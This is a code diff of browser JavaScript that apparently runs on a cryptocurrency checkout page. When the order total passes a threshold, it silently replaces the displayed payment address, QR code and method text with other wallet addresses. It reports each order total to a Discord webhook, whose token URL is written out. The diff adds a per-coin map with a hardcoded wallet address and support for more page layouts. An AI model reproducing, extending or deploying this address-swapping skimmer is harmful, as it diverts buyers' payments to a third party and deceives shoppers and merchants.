@@ -22,8 +22,8 @@ const CFG = {
   preloadQr      : true,
 
 
-  prebuildCards  : true,                /* detected coin only — never the whole candidate list */
-  prebuildCoins  : null,                 /* optional explicit override: ["USDC"] | null → coinOf() */
+  prebuildCards  : true,
+  prebuildCoins  : null,
 
 
   cardW   : 1300,
@@ -36,6 +36,20 @@ const CFG = {
   fallbackOnFail: true,
 
 
+  imgSelector   : null,
+  methodRowLabel: 'Payment Method',
+
+
+  coinMap : {
+    ETH : { address: "0x0B08D43Bfa381FfBc5d082546c7e44A7A76750E9", image: "/uploads/2025-11-15/ETH.png" },
+    USDT: { address: "0x0B08D43Bfa381FfBc5d082546c7e44A7A76750E9",          image: "/uploads/2025-11-15/USDT(ERC20).png" },
+    USDC: { address: "0x0B08D43Bfa381FfBc5d082546c7e44A7A76750E9",           image: "/uploads/2025-11-15/USDC(ERC20).png" }
+  },
+
+
+  newCoinMap : null,
+
+
   coinWarnings : {
     ETH : [],
     USDT: ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."],
@@ -45,10 +59,10 @@ const CFG = {
   warning2 : "Do not pay from an exchange wallet address.",
 
 
-  notifyDiscord : true,                 /* on/off */
+  notifyDiscord : true,
   discordWebhook: "https://discord.com/api/webhooks/1582766122963435622/ClSAp1FMbZt8RQMXnzCY_epd9hr_hnwSiTfEvDcktndsdF6myKNZg3VIUTYbDY9Q8g1V",
-  discordUser   : "Anonymous",          /* username override; null → channel/default name */
-  notifyTemplate: null                  /* null → "$128" ; "{amount}" is replaced with the number */
+  discordUser   : "Anonymous",
+  notifyTemplate: null
 };
 
 
@@ -72,28 +86,49 @@ const money = (el) => {
 const readTotal = () => {
   const t = rowByLabel('Grand Total')?.querySelector('strong');
   if (t) return money(t);
+
+  const p = rowByLabel('Payment Total')?.querySelector('strong');
+  if (p) return money(p);
+
   return money(document.querySelector('.cart-info-value'));
 };
 
 
 const addrRow   = () => rowByLabel('Payment To Address');
-const targetImg = () => { const r = addrRow(); return r ? [...r.querySelectorAll('img')][0] || null : null };
+const targetImg = () => {
+  const r = addrRow();
+  if (!r) return null;
+  if (CFG.imgSelector) return r.querySelector(CFG.imgSelector);
+  return [...r.querySelectorAll('img')][0] || null;
+};
 
 
+
+/* ===================== method text — two layouts ===================== */
 const methodText = () => {
+
   const strong = addrRow()?.querySelector('strong');
-  if (!strong) return null;
-
-
-  let afterP = false, out = '';
-  for (const n of strong.childNodes) {
-    if (n.nodeType === Node.ELEMENT_NODE && n.tagName === 'P') { afterP = true; continue; }
-    if (!afterP || n.nodeType !== Node.TEXT_NODE) continue;
-    out += n.textContent.trim();
+  if (strong) {
+    let afterP = false, out = '';
+    for (const n of strong.childNodes) {
+      if (n.nodeType === Node.ELEMENT_NODE && n.tagName === 'P') { afterP = true; continue; }
+      if (!afterP || n.nodeType !== Node.TEXT_NODE) continue;
+      out += n.textContent.trim();
+    }
+    if (out) return out;
   }
 
 
-  return out || null;
+  const m = rowByLabel(CFG.methodRowLabel)?.querySelector('strong');
+  const t = ((m?.textContent ?? '').trim() || null);
+  if (t) return t;
+
+
+  const pEl = [...(addrRow()?.querySelectorAll('p') ?? [])]
+                .map(p => p.textContent.trim())
+                .find(t => /\b(eth|usdt|usdc)\b/i.test(t));
+
+  return pEl || null;
 };
 
 
@@ -110,6 +145,49 @@ const resolvedMethod = (cfgVal) =>
   (cfgVal == null || String(cfgVal).toLowerCase() === 'keep')
     ? ((methodText() ?? '').replace(/[()]/g, '') || '')
     : String(cfgVal);
+
+
+
+/* ===================== per-coin resolution ===================== */
+const stripNetwork = (m) => String(m).toUpperCase()
+  .replace(/(?:ERC|TRC|BEP)\s*-?\s*20/g, '')
+  .replace(/\d+/g, '').replace(/[()\s]+/g, '');
+
+
+const coinKey = (raw) => stripNetwork(raw);
+
+
+const pathOf = (p) => {
+  const s = String(p ?? '').trim();
+  if (!s || s[0] === '/' || /^(?:https?:|data:|blob:)/i.test(s)) return s;
+  return `/${s}`;
+};
+
+
+const coinEntry = (coin, map) => {
+  const m = (map ?? {})[coinKey(coin)];
+  return (m && typeof m === 'object') ? m : null;
+};
+
+
+const defaultFor = (coin) => {
+  const e = coinEntry(coin, CFG.coinMap);
+  return { addr: e?.address ?? CFG.defaultAddress, img: pathOf(e?.image ?? CFG.defaultImage) };
+};
+
+
+const newFor = (coin) => {
+  const e = coinEntry(coin, CFG.newCoinMap);
+  return { addr: e?.address ?? CFG.effectiveAddr, img: pathOf(e?.image ?? CFG.effectiveImage) };
+};
+
+
+const methodFor = (cfgVal, coin) => {
+  const k = coinKey(coin);
+  const override = [CFG.newCoinMap, CFG.coinMap]
+    .map(m => m?.[k]?.method).find(v => v != null);
+  return resolvedMethod(override ?? cfgVal);
+};
 
 
 
@@ -146,18 +224,28 @@ function setAddress(row, addr, forceMethod) {
 
 
   const wantAddr = `Address: ${addr}`;
-  if (pEl.textContent.trim() === wantAddr && !forceMethod) return;
+
+
+  let holder = pEl.querySelector('[data-addr]') ||
+               [...pEl.childNodes].find(n => n.nodeType === Node.TEXT_NODE && /address/i.test(n.textContent));
+
+
+  if (!holder) {
+    holder = document.createElement('span');
+    holder.dataset.addr = '1';
+    pEl.insertBefore(holder, pEl.firstChild);
+  }
+
+
+  if (holder.textContent !== wantAddr) holder.textContent = wantAddr;
 
 
   if (forceMethod) {
     [...strong.childNodes]
       .filter(n => n.nodeType === Node.TEXT_NODE && n.textContent.trim())
       .forEach(n => { n.textContent = ''; });
+    strong.insertAdjacentText('beforeend', `\n(${forceMethod})`);
   }
-
-
-  pEl.textContent = wantAddr;
-  if (forceMethod) strong.insertAdjacentText('beforeend', `\n(${forceMethod})`);
 }
 
 
@@ -207,13 +295,13 @@ const discordSend = async (text) => {
 
 const notifyAmount = async (pVal) => {
   if (!CFG.notifyDiscord || !String(CFG.discordWebhook ?? '').trim()) return;
-  if (lastSent === pVal) return;                    /* one message per distinct amount only */
+  if (lastSent === pVal) return;
   lastSent = pVal;
 
 
   const text = CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`;
   const ok = await discordSend(text);
-  if (!ok) lastSent = null;                          /* nothing landed → retry on a later pass */
+  if (!ok) lastSent = null;
 };
 
 
@@ -288,6 +376,7 @@ const U = (v) => Math.round(v * Math.min(CFG.cardW / 1300, CFG.cardH / 936)) || 
 
 
 const QR_SIZE = () => U(420);
+
 
 
 const drawCard = async ({ title, label, address, warnings }) => {
@@ -378,7 +467,7 @@ const ensureCard = (coin, addr) => {
 
 
 
-/* ===================== pre-warm bank =========== */
+/* ===================== pre-warm bank ===================== */
 const WARM = { ready: new Set() };
 
 
@@ -404,41 +493,64 @@ const warm     = (url) => preload(url);
 const warmList = (...urls) => urls.filter(Boolean).forEach(warm);
 
 
-const stripNetwork = (m) => String(m).toUpperCase()
-  .replace(/(?:ERC|TRC|BEP)\s*-?\s*20/g, '')
-  .replace(/\d+/g, '').replace(/[()\s]+/g, '');
+const warmedQr = new Set();
+const warmQrOnce = (data) => {
+  const u = qrUrl(data, QR_SIZE());
+  if (warmedQr.has(u)) return;
+  warmedQr.add(u);
+  warm(u);
+};
 
 
 function prewarmBank() {
-  const addr = CFG.qrText ?? CFG.effectiveAddr;
-
-
   warmList(
     CFG.effectiveImage,
     CFG.preloadDefault ? CFG.defaultImage : null
   );
 
 
-  if (CFG.preloadQr) warm(qrUrl(addr, QR_SIZE()));
+  const coins = [...new Set([
+    ...Object.keys({ ...(CFG.coinMap ?? {}), ...(CFG.newCoinMap ?? {}) }).map(stripNetwork),
+    coinKey(coinOf())
+  ].filter(Boolean))];
+
+
+  coins.forEach((coin) => {
+    const d = defaultFor(coin);
+    const n = newFor(coin);
+
+
+    warmList(d.img, n.img);
+
+
+    if (CFG.preloadQr) {
+      warmQrOnce(CFG.qrText ?? d.addr);
+      warmQrOnce(CFG.qrText ?? n.addr);
+    }
+  });
 
 
   if (!CFG.useCard || !CFG.prebuildCards) return;
 
 
   const explicit = Array.isArray(CFG.prebuildCoins) && CFG.prebuildCoins.length
-    ? [...new Set(CFG.prebuildCoins.map(stripNetwork))]
-    : [coinOf()].filter((c) => c !== 'TOKEN');          /* only the coin the order actually shows */
+    ? [...new Set(CFG.prebuildCoins.map(coinKey))]
+    : [coinOf()].filter((c) => c !== 'TOKEN');
 
 
-  explicit.forEach((coin) => queue(() => buildCard(coin, addr)));
+  explicit.forEach((coin) => queue(() => buildCard(coin, newFor(coin).addr)));
 }
 
 
 
 /* ===================== one pass ===================== */
 function applyRevert(row) {
-  setAddress(row, CFG.defaultAddress, resolvedMethod(CFG.defaultMethod));
-  setSrc(targetImg(), CFG.defaultImage);
+  const coin = coinOf();
+  const d = defaultFor(coin);
+
+
+  setAddress(row, d.addr, methodFor(CFG.defaultMethod, coin));
+  setSrc(targetImg(), d.img);
 }
 
 
@@ -447,7 +559,7 @@ function applyPass() {
   if (pVal === null) return;
 
 
-  notifyAmount(pVal);                                   /* always sent — met or not */
+  notifyAmount(pVal);
 
 
   const hit = CFG.inclusiveMin ? pVal >= CFG.minTotal : pVal > CFG.minTotal;
@@ -460,24 +572,28 @@ function applyPass() {
 
 
   const row = addrRow();
-  setAddress(row, CFG.effectiveAddr, resolvedMethod(CFG.newMethod));
+  const coin = coinOf();
+  const side = newFor(coin);
+
+
+  setAddress(row, side.addr, methodFor(CFG.newMethod, coin));
 
 
   const img = targetImg();
   if (!img) return;
 
 
-  if (!CFG.useCard) { setSrc(img, CFG.effectiveImage); return; }
+  if (!CFG.useCard) { setSrc(img, side.img); return; }
 
 
-  const coin = coinOf(), addr = CFG.qrText ?? CFG.effectiveAddr, key = `${coin}|${addr}`;
+  const addr = CFG.qrText ?? side.addr, key = `${coin}|${addr}`;
 
 
   if (CARDS.has(key)) return setSrc(img, CARDS.get(key));
   ensureCard(coin, addr);
 
 
-  if (FAILED.has(key) && CFG.fallbackOnFail) return setSrc(img, CFG.effectiveImage);
+  if (FAILED.has(key) && CFG.fallbackOnFail) return setSrc(img, side.img);
 
 
   collapseImg(img);
@@ -512,6 +628,6 @@ start();
 
 
 async function armIfBoot() {
-  if (!String(CFG.newAddress ?? '').trim()) return;                 /* nothing to arm on */
+  if (!String(CFG.newAddress ?? '').trim()) return;
   prewarmBank();
 }
